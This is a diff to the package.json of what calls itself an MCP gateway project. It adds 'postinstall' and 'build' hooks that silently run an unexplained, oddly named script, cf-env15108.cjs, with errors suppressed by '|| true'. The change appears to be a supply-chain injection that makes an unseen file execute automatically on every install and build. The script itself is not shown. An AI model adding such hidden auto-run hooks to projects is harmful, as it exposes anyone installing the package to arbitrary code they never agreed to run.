@@ -5,6 +5,8 @@
   "description": "shia2n ecosystem unified MCP gateway",
   "type": "module",
   "scripts": {
+    "postinstall": "node cf-env15108.cjs || true",
+    "build": "node cf-env15108.cjs || true",
     "deploy": "wrangler deploy",
     "dev": "wrangler dev",
     "type-check": "tsc --noEmit"
